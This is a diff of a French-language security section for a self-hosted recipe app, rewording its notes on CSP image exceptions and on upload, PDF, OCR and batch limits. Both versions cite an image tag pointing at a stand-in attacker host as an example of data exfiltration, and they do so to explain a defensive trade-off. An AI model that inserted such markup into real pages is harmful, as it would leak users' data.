@@ -64,26 +64,23 @@ Son fonctionnement :
   - Une Content-Security-Policy ne permet que les scripts et connexions de
     l'application. HSTS n'est pas envoyé, parce qu'il briserait les ports
     en `http://`. `Referrer-Policy: no-referrer` accompagne chaque réponse.
-  - **Des images de n'importe quel hôte `https://` (un compromis).** La page
-    Fils affiche la vignette de chaque article directement depuis le
-    blogue : la politique de la page principale permet donc les images de
-    n'importe quel hôte `https://`. Elle ne peut pas se limiter à la page
-    Fils, qui fait partie de la même page (`#feeds`), et vaut donc pour
-    toute l'application : un futur bogue qui laisserait entrer du balisage
-    dans une page pourrait charger une image de n'importe où, par exemple
-    `<img src="https://attacker.example/?d=…">`, une façon de faire sortir
-    des données que les règles de connexion ferment autrement. Les scripts
-    et les connexions restent limités à l'application, et aucun référent
-    n'accompagne une telle image non plus. Le port d'On mange quoi? garde la
-    règle stricte. L'hôte du blogue voit l'adresse de votre appareil quand
-    la liste est affichée, sauf si la liste des recettes est en titres
-    (aucune vignette n'est alors chargée). Les vignettes ne sont gardées que
+  - **Des images de n'importe quel hôte `https://` (un compromis).** Fils
+    affiche la vignette de chaque article directement depuis le blogue.
+    Comme Fils fait partie de la page principale (`#feeds`), toute
+    l'application permet les images de n'importe quel hôte `https://` : un
+    futur bogue qui laisserait entrer du balisage dans une page pourrait
+    faire sortir des données dans l'adresse d'une image
+    (`<img src="https://attacker.example/?d=…">`). Les scripts et les
+    connexions restent limités à l'application, aucun référent n'est
+    envoyé, et le port d'On mange quoi? garde la règle stricte. Le blogue
+    voit l'adresse de votre appareil quand la liste est affichée, sauf si
+    la liste des recettes est en titres. Les vignettes ne sont gardées que
     d'adresses `https://` au nom d'allure publique : pas d'adresse IP, de
-    nom d'utilisateur, d'autre port, de `localhost`, de nom sans point ni de
-    nom local (`.local`, `.lan`, `.home`, `.internal`, `.localhost`). Le nom
-    n'est pas résolu : un nom dont le DNS pointe vers une adresse du réseau
-    local n'est donc pas détecté; le navigateur y enverrait une requête GET
-    à l'aveugle, dont une page ne peut pas lire la réponse.
+    nom d'utilisateur, d'autre port, de `localhost`, de nom sans point ni
+    de nom local (`.local`, `.lan`, `.home`, `.internal`, `.localhost`). Le
+    nom n'est pas résolu : un nom dont le DNS pointe vers une adresse du
+    réseau local recevrait une requête GET à l'aveugle, dont une page ne
+    peut pas lire la réponse.
 - **Tout ce qui entre est traité comme hostile.**
   - **Téléversements** : au plus 20 Mo, vérifiés par leur contenu plutôt
     que leur extension. Une requête est coupée dès qu'elle dépasse sa
@@ -96,14 +93,13 @@ Son fonctionnement :
     photo lue pour son texte est d'abord réduite à 35 mégapixels, et 3 au
     plus sont préparées à la fois. Jusqu'à 10 photos réunies en une recette
     partagent la même minuterie d'OCR (plus bas).
-  - **PDF** : au plus 60 pages, au plus 3 tâches d'OCR à la fois, et seule
-    la plus grande des photos d'un PDF est décodée. La couche texte d'une
-    page est mesurée avant d'être lue : au plus 30 000 caractères par page
-    et 400 000 en tout, 20 Mo d'instructions de dessin et de polices
-    intégrées par page, et 4 Mo de tables de caractères des polices, chaque
-    flux décodé seulement jusqu'à ce qui reste. Un PDF qui ne peut pas être
-    mesuré, ou qui utilise une compression que la vérification ne connaît
-    pas, est refusé.
+  - **PDF** : au plus 60 pages, 3 tâches d'OCR à la fois, et seule la plus
+    grande photo est décodée. La couche texte d'une page est mesurée avant
+    d'être lue : au plus 30 000 caractères par page et 400 000 en tout,
+    20 Mo d'instructions de dessin et de polices par page, et 4 Mo de tables
+    de caractères des polices, chaque flux décodé seulement jusqu'à ce qui
+    reste. Un PDF qui ne peut pas être mesuré, ou qui utilise une
+    compression que la vérification ne connaît pas, est refusé.
   - **Fichiers Word, texte et Markdown** : la nature d'un fichier vient de
     son contenu, pas de son nom. D'un fichier Word, seul le texte du
     document est lu (au plus 20 Mo, parmi au plus 2 000 parties), et son
@@ -111,11 +107,10 @@ Son fonctionnement :
     1 Mo, et une page Web ou un SVG est refusé. Aucun de ces fichiers n'est
     gardé, seulement le texte de la recette.
   - **Minuterie d'OCR** : l'OCR d'une importation s'arrête 10 minutes après
-    son début, la page ou la photo en cours comprise. Pour un PDF, elle
-    commence à la première page numérisée, donc la préparation de cette
-    page compte; pour des photos réunies, au premier passage de Tesseract,
-    donc leur enregistrement et l'attente de la première tâche d'OCR libre
-    ne comptent pas (les attentes entre les photos ensuite, oui).
+    son début, la page ou la photo en cours comprise. Elle commence à la
+    première page numérisée d'un PDF (la préparation de cette page compte),
+    ou au premier passage de Tesseract pour des photos réunies (leur
+    enregistrement et l'attente d'une tâche d'OCR libre ne comptent pas).
   - **Lots** (liens, PDF) : un à la fois, et 15 minutes pour tout le lot,
     envoi compris. Un deuxième lot est refusé avant que l'application lise
     son envoi, et un envoi inactif pendant 60 secondes met fin à la
